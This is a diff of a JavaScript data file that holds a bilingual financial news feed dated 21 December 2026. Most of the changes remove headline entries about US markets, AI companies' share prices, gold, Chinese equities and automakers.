-     "summary": "美东时间周一，美股三大指数高开低走，截至发稿，道琼斯指数涨0.19%，标普500指数涨0.23%， 纳斯达克 综合 指数持平。 “科技七巨头”普涨，截至发稿， 苹果 涨0.42%， 谷歌-C 涨2.49%， 英伟达 持平， 微软 涨1.88%， 亚马逊 涨1.26%，Meta涨2.11%， 特斯拉 涨0.03%。 半导体 板块走弱，截至发稿， 应用材料 跌5.21%，泛林集团跌5.04%， 阿斯麦 跌3.07%， SK海力士 跌2.71%， 希捷科技 跌2.29%， 美光科技 跌1.41%。 商品市场方面，国际金银价格走弱，截至发稿，现货 黄金 跌1.09%，报3621.78美元/盎司；现货 ",
-     "source": "东方财富资讯",
-     "zh": "美股三大指数高开低走 半导体板块走弱 国际金银价格同步下挫"
-    },
-    {
-     "title": "SpaceX shares hit Trump Accounts on Monday, earlier than expected",
-     "link": "https://www.cnbc.com/2026/12/21/spacex-trump-accounts.html",
-     "pubDate": "Mon, 21 Dec 2026 17:09:46 GMT",
-     "summary": "Trump Account holders have started to receive the first widespread distribution of SpaceX shares.",
-     "source": "CNBC",
-     "zh": "SpaceX shares hit Trump Accounts on Monday, earlier than expected"
     },
     {
      "title": "10-year Treasury retakes 5%. Here’s why it’s rising before the holidays",
@@ -2410,14 +2482,6 @@ window.INDUSTRY_DATA = {
      "zh": "纳入纳指100首日，Anthropic盘中重挫11%，OpenAI融资条件收紧"
     },
     {
-     "title": "Rubio confirms U.S. is not close to resolving Iran war as attacks in Hormuz continue",
-     "link": "https://www.cnbc.com/2026/12/21/us-iran-war-trump-hormuz-rubio.html",
-     "pubDate": "Mon, 21 Dec 2026 16:02:38 GMT",
-     "summary": "Speaking in an interview to Fox News, Rubio said \"no\" when asked if the U.S. was any closer to a resolution of the conflict.",
-     "source": "CNBC",
-     "zh": "Rubio confirms U.S. is not close to resolving Iran war as attacks in Hormuz continue"
-    },
-    {
      "title": "硅谷银行倒闭三年后，美国银行业流动性监管改革被曝搁浅",
      "link": "https://wallstreetcn.com/articles/3788611",
      "pubDate": "Mon, 21 Dec 2026 23:38:34 +0800",
@@ -2432,70 +2496,6 @@ window.INDUSTRY_DATA = {
      "summary": "A trader who made $300 million timing the stock-market low in March is now sizing up another monster trade for a potential billion-dollar payoff.",
      "source": "CNBC",
      "zh": "Trader who made $300 million timing March low makes new bullish S&P 500 bet"
-    },
-    {
-     "title": "Anthropic股价跌超10% 行业大佬接连批评其AI研究限制政策",
-     "link": "https://finance.eastmoney.com/news/1351,202612213960563228.html",
-     "pubDate": "Mon, 21 Dec 2026 23:07:17 +0800",
-     "summary": "Anthropic （ANT）美股股价跌超10%，报139.56美元。此前，该股已连续六个交易日上涨。消息面上， Anthropic 于今日正式纳入 纳斯达克 100指数。近期， Anthropic 因宣布限制外部用户使用未来版本Claude开展大语言模型预训练研究而陷入争议。 英伟达 官方账号公开质疑限制研究的做法，埃隆·马斯克对此表示认同，前Meta首席AI科学家Yann LeCun也呼吁用户停止使用Claude。Hugging Face CEO Clément Delangue等业内人士则批评该政策可能加剧AI技术和能力向少数公司集中。社交媒体上还出现了抵制Claude的“Declaud",
-     "source": "东方财富资讯",
-     "zh": "Anthropic股价跌超10% 行业大佬接连批评其AI研究限制政策"
-    },
-    {
-     "title": "魏牌首闯纯电赛道 长城汽车高端化迎来关键一战",
-     "link": "http://www.eeo.com.cn/2026/1221/1134630.shtml",
-     "pubDate": "Mon, 21 Dec 2026 22:57:27 +0800",
-     "summary": "此次双车上市，意味着魏牌在插混、混动之外补齐纯电拼图，使其在30万级新能源SUV市场有了纯电支点。",
-     "source": "经济观察网",
-     "zh": "魏牌首闯纯电赛道 长城汽车高端化迎来关键一战"
-    },
-    {
-     "title": "高盛：科技股回调对全美房价冲击有限，科技重镇的高价房更脆弱",
-     "link": "https://wallstreetcn.com/articles/3788592",
-     "pubDate": "Mon, 21 Dec 2026 22:42:40 +0800",
-     "summary": "美国股市与房地产市场存在紧密的财富效应联系，但美股科技板块下跌对美国住房市场的影响并不均衡。科技产业集中、居民财富高度依赖股票和期权收入、住房供给又相对受限的地区，往往面临更大的房价下行压力。 据高盛最新报告，通过复盘2001年互联网泡沫破裂和2022年科技股大跌两轮行情发现， 美股科技股调整对美国全国房价的直接冲击通常有限，但旧金山、西雅图等科技重镇受到的影响明显更大。 高盛认为，本轮美股科技股回调造成的财富损失远小于前两轮，对美国全国楼市的直接威胁相对可控，但AI应用加速可能引发的就业冲击，是部分地区房价面临的重要下行风险。 截至2026年12月，标普500指数较历史高点下跌约7%，纳斯达",
-     "source": "华尔街见闻",
-     "zh": "高盛：科技股回调对全美房价冲击有限，科技重镇的高价房更脆弱"
-    },
-    {
-     "title": "AI股延续反弹势头，美股走高，英伟达涨超2%，Anthropic跌超5%，美元走弱，金油齐跌",
-     "link": "https://wallstreetcn.com/articles/3788567",
-     "pubDate": "Mon, 21 Dec 2026 22:38:59 +0800",
-     "summary": "人工智能类股的反弹势头延续至新一周，提振美股股指期货，市场对美股年末强势收官的预期随之升温。 周一美股开盘，道指涨0.31%，标普500指数涨0.59%，纳指涨0.86%。 个股方面，Anthropic跌5.3%，该股今日正式纳入纳斯达克100指数。X-Energy涨12%，公司与亚马逊和Vistra将推进美国宾州1吉瓦先进小型模块化反应堆项目。英伟达涨2.2%、甲骨文涨3%、Coreweave涨2.4%。 美国国债收益率延续升势，10年期日内涨近5个基点，现报5.025%。 韩国首尔综指涨幅扩大至3%，三星电子涨超4%；韩国市场监管机构负责人表示，韩国股市稳定基金已经启动，监管层还在讨论将个",
-     "source": "华尔街见闻",
-     "zh": "AI股延续反弹势头，美股走高，英伟达涨超2%，Anthropic跌超5%，美元走弱，金油齐跌"
-    },
-    {
-     "title": "OpenAI launches Voyager, bringing advanced models and capabilities to select companies",
-     "link": "https://www.cnbc.com/2026/12/21/openai-launches-voyager-program-select-companies-researchers.html",
-     "pubDate": "Mon, 21 Dec 2026 14:37:49 GMT",
-     "summary": "OpenAI is making a new model called GPT-Ada, which has been \"transformative\" internally, available through Voyager.",
-     "source": "CNBC",
-     "zh": "OpenAI launches Voyager, bringing advanced models and capabilities to select companies"
-    },
-    {
-     "title": "海外大行加速布局“数字黄金”，黄金市场再迎投资革命？",
-     "link": "https://wallstreetcn.com/articles/3788605",
-     "pubDate": "Mon, 21 Dec 2026 22:34:22 +0800",
-     "summary": "黄金市场正从传统的实物交易向数字化持有、交易和融资延伸，海外大型银行开始争夺黄金资产数字化带来的新市场。 11月，JPMorgan、HSBC与StoneX在伦敦完成了一笔以池化黄金权益（Pooled Gold Interests，PGI）结算的实盘交易，在不移动金条的情况下实现所有权转移、清算结算和抵押品使用。与此同时，HSBC面向中国香港零售客户推出黄金代币XGT，将黄金投资拆分至0.001金衡盎司。 据HSBC全球外汇研究团队12月发布的《外汇展望》， 截至11月25日，全球流通中的黄金代币总值达到43.5亿美元。 其中，Tether Gold（XAUT）约26亿美元，Paxos Gold",
-     "source": "华尔街见闻",
-     "zh": "海外大行加速布局“数字黄金”，黄金市场再迎投资革命？"
-    },
-    {
-     "title": "中国股市利好来袭！摩根士丹利王滢：A股周期谷底大概率已过",
-     "link": "https://stock.eastmoney.com/news/11215,202612213960535364.html",
-     "pubDate": "Mon, 21 Dec 2026 22:19:35 +0800",
-     "summary": "近期， 高盛 、 摩根大通 和 摩根士丹利 相继发布2027年中国股市展望，集体看好明年中国股市表现。 对于沪深300指数， 摩根大通 预计到2027年底基准目标为 4800点 ，并设定了乐观情景5600点、悲观情景3500点； 摩根士丹利 和 高盛 给出的目标点位分别为4550点和4500点。 以12月21日亚洲交易时段尾盘的指数水平计算，按照基准情形，三家投行预计沪深300指数还有 约11%至18%的上涨空间 。 摩根士丹利 王滢：A股周期谷底大概率已过 近日，摩根士丹利中国首席股票策略师王滢团队发布研报指出，摩根士丹利A股情绪指标（MSASI） 由13%回升至19% ，但仍低于22%的过",
-     "source": "东方财富资讯",
-     "zh": "中国股市利好来袭！摩根士丹利王滢：A股周期谷底大概率已过"
-    },
-    {
-     "title": "元戎启行拿下国资定点、瞄准海外大厂",
-     "link": "https://wallstreetcn.com/articles/3788609",
-     "pubDate": "Mon, 21 Dec 2026 22:16:25 +0800",
-     "summary": "作者 | 周智宇 华尔街见闻12月21日从知情人士处获悉，自动驾驶公司元戎启行近期新获一家国资背景汽车品牌的项目定点，公司与多家海外大型车企的合作也在持续推进。 知情人士也向华尔街见闻确认，12月21日开启预订的赛豆汽车AIVA ME7也搭载元戎启行方案。这款车由赛力斯参股、搭载豆包座舱，字节跳动此前明确回应与赛豆无股权合作。在辅助驾驶上，新车并未沿用赛力斯熟悉的华为乾崑，转而选了元戎启行。 截至2026年底，国内智驾供应商分化加剧，毫末智行停工、奇瑞大卓智能并回总院后，车企外采门槛越抬越高。元戎启行此前公开客户以长城汽车、吉利汽车、零跑汽车等民营车企为主，此番切入赛豆、拿下国资定点并持续推进",
-     "source": "华尔街见闻",
-     "zh": "元戎启行拿下国资定点、瞄准海外大厂"
     }
    ]
   },
